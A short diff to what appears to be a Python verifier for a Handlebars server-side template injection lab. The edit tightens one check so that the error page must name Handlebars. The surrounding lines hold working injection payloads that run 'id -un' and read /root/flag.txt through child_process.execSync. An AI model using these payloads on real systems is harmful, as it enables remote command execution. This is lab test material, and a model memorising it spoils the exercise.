@@ -72,7 +72,11 @@ def main():
     status, body = post(base, 'student@example.invalid')
     passed.append(check('email reflected in response', status == 200 and 'student@example.invalid' in body, body))
     status, body = post(base, '{{7*7}}')
-    passed.append(check('malformed Handlebars expression errors', status == 500 and 'Error' in body, body))
+    passed.append(check(
+        'Handlebars parser is identified by the error stack',
+        status == 500 and 'Error' in body and 'handlebars' in body.lower(),
+        body,
+    ))
     status, body = post(base, handlebars_rce("process.mainModule.require('child_process').execSync('id -un')"))
     passed.append(check('SSTI -> child_process -> root', status == 200 and 'root' in body, body))
     status, body = post(base, handlebars_rce("process.mainModule.require('child_process').execSync('cat /root/flag.txt')"))
